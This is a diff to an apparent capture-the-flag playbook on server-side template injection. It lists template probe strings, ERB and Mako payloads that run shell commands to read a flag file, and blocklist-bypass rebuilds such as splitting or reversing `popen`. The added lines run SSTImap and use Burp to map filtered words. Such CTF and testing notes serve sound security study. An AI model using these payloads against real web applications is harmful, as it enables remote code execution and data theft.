@@ -8,6 +8,7 @@ Technique note: [ssti](../05-injection/ssti.md).
 Send as the value (and as a stored note, if it's a board): `zz{{7*7}}zz`, `zz${7*7}zz`, `zz<%= 7*7 %>zz`, `zz#{7*7}zz`.
 ```bash
 python scripts/injection/ssti_probe.py "$T/report" --data 'header=FUZZ'
+python SSTImap/sstimap.py -u "$T/report" -d 'header=*' -m POST             # standard tool
 ```
 | You see | Go |
 |---|---|
@@ -56,6 +57,10 @@ ERB     <%= `cat /flag/flag` %>        Mako ${__import__('os').popen('cat /flag/
 python scripts/injection/ssti_filter_probe.py "$T/post" --data "message=FUZZ" --view "$T/"           # which words are blocked
 python scripts/injection/ssti_filter_probe.py "$T/post" --data "message=FUZZ" --view "$T/" --chain   # where the chain breaks
 ```
+Standard tools: Burp Intruder on `message` with the words of the chain (`__class__`, `config`,
+`request`, `self`, `_`, `.`, `[`, `|attr`…) one per request to see which are blocked (read the
+result page in Repeater if the output is stored); then send the chain growing one piece at a time
+in Repeater. SSTImap mostly gives up behind a blocklist.
 | Blocked piece | Rebuild with |
 |---|---|
 | a word as attribute (`popen`, `read`, `globals`) | `\|attr('po'~'pen')`, `\|attr('nepop'\|reverse)` |
